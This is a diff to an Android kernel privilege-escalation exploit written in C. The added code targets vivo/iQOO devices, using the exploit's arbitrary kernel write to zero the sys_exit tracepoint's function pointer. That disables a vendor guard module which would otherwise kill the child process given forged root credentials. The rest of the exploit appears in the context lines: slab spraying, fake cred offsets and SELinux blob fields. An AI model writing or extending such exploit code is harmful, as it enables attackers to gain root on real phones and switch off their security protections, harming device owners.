@@ -185,6 +185,10 @@ struct target_profile
     unsigned long long fullcap;
     unsigned long long selinux_blob_off;
     unsigned long long selinux_sid_kernel;
+    /* vivo/iQOO vr.ko: zero tracepoint.funcs of __tracepoint_sys_exit so the
+     * vendor sys_exit probe cannot kill a child whose euid was planted. */
+    unsigned long long vivo_sys_exit_tp;
+    unsigned long long vivo_tp_funcs_off;
     /* 5.15/6.1 free order-1 slab pages through the PCP lists.  The
      * mm_page_free event still fires, but those profiles also gate the
      * spray on /proc/slabinfo to confirm the victim's timers are gone. */
@@ -249,6 +253,8 @@ static char g_kernel[256] = "unknown";
  * the 0x0 and 0x8 field orderings in one write. */
 #define SELINUX_BLOB_OFF (g_tgt->selinux_blob_off)
 #define SELINUX_SID_KERNEL ((unsigned)g_tgt->selinux_sid_kernel)
+#define VIVO_SYS_EXIT_TP (g_tgt->vivo_sys_exit_tp)
+#define VIVO_TP_FUNCS_OFF (g_tgt->vivo_tp_funcs_off)
 /*
  * Fake cred offset from the stale rb_node.
  *
@@ -419,6 +425,8 @@ static void parse_conf_line(char *line)
     else if (!strcmp(key, "init_groups")) g_cfg.init_groups_static = num;
     else if (!strcmp(key, "selinux_blob_off")) g_cfg.selinux_blob_off = num;
     else if (!strcmp(key, "selinux_sid_kernel")) g_cfg.selinux_sid_kernel = num;
+    else if (!strcmp(key, "vivo_sys_exit_tp")) g_cfg.vivo_sys_exit_tp = num;
+    else if (!strcmp(key, "vivo_tp_funcs_off")) g_cfg.vivo_tp_funcs_off = num;
     else if (!strcmp(key, "page_size")) g_cfg.page_size = (unsigned long)num;
     else if (!strcmp(key, "page_shift")) g_cfg.page_shift = (unsigned int)num;
     else if (!strcmp(key, "slab_order")) g_cfg.slab_order = (unsigned int)num;
@@ -725,6 +733,12 @@ static int selfcheck_profile(void)
              " (%s)\n", maxoff + TIMER_NODE_OFF, end, ss,
              end <= ss ? "fits" : "spills -> run_plant retries");
     }
+    if (VIVO_SYS_EXIT_TP || VIVO_TP_FUNCS_OFF)
+        CHECK(VIVO_SYS_EXIT_TP && VIVO_TP_FUNCS_OFF >= 0x30 &&
+              VIVO_TP_FUNCS_OFF <= 0x80 && (VIVO_TP_FUNCS_OFF & 7) == 0,
+              "vivo sys_exit tp %#llx funcs_off %#llx pair is complete",
+              (unsigned long long)VIVO_SYS_EXIT_TP,
+              (unsigned long long)VIVO_TP_FUNCS_OFF);
 #undef CHECK
 
     logf("[selfcheck] %s (%d failure%s)\n", bad ? "FAILED" : "ok", bad,
@@ -2803,6 +2817,53 @@ static int stage_write(unsigned long long target, int mode,
     return -1;
 }
 
+/*
+ * vivo/iQOO vr.ko hooks the sys_exit tracepoint and kills any task whose
+ * thread_info marker bytes are set once it returns from a syscall with
+ * euid/fsuid 0.  A child whose cred was planted therefore dies on the
+ * read() that wakes it, before it can report (the parent sees exit status 0
+ * and "child report missing").  Zeroing __tracepoint_sys_exit.funcs makes
+ * __traceiter_sys_exit() return immediately, so the guard probe never runs.
+ * The write is repeated because one plant can miss the reclaimed slab; all
+ * writes target the same pointer, so an extra landed zero is harmless.
+ */
+static int disable_vivo_sys_exit_probe(unsigned char *raw)
+{
+    if (!VIVO_SYS_EXIT_TP)
+        return 0;
+    if (!VIVO_TP_FUNCS_OFF)
+    {
+        logf("[!] vivo vr.ko: vivo_tp_funcs_off is unset; sys_exit probe left "
+             "armed\n");
+        return -1;
+    }
+    if (!g_slide_known)
+    {
+        logf("[!] vivo vr.ko: no KASLR slide; sys_exit probe left armed\n");
+        return -1;
+    }
+
+    unsigned long long target = VIVO_SYS_EXIT_TP + g_slide + VIVO_TP_FUNCS_OFF;
+    int landed = 0;
+
+    logf("[+] vivo vr.ko guard: clearing __tracepoint_sys_exit.funcs at %#llx\n",
+         target);
+    for (int attempt = 1; attempt <= 4; attempt++)
+    {
+        if (stage_write(target, 0, "vivo_sys_exit_tp", raw, NULL) == 0)
+            landed++;
+        else
+            logf("[!] vivo sys_exit probe plant %d failed\n", attempt);
+    }
+    if (!landed)
+    {
+        logf("[-] vivo sys_exit probe neutralization failed\n");
+        return -1;
+    }
+    logf("[+] vivo sys_exit probe neutralized (%d/4 zero plants)\n", landed);
+    return 0;
+}
+
 #define SPRAY_THREADS 8
 #define SPRAY_SOCKS 2048
 /*
@@ -4507,6 +4568,11 @@ int main(int argc, char **argv)
             park_forever("fake uid fix failed");
         if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
             park_forever("fake euid fix failed");
+    }
+    if (VIVO_SYS_EXIT_TP)
+    {
+        if (disable_vivo_sys_exit_probe(raw) != 0)
+            park_forever("vivo sys_exit probe write failed");
     }
     logf("[+] cred writes landed, waking child\n");
 
